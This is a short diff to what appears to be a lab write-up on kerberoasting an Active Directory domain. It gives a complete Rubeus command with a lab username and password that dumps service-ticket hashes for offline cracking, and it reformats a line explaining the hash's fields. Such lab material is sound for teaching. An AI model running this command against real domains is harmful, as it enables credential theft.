@@ -27,8 +27,7 @@ Attack Map:
 **Using Rubeus.exe to initiate a kerberoast: (preloaded onto C:\Tools\)**
 - `C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws08.local\student01 /credpassword:ChamplainWaze! /format:hashcat /outfile:hashes.txt /nowrap`
 
-`svc_sql$ws08.local$MSSQLSvc`
-Account name **$** realm **$** SPN
+`svc_sql$ws08.local$MSSQLSvc` --> Account name **$** realm **$** SPN
 
 - First Hash with Account Name and SPN highlighted:
 - <img width="727" height="311" alt="image" src="https://github.com/user-attachments/assets/30a784e8-b4ba-4278-abe2-a2b0b50c6782" />
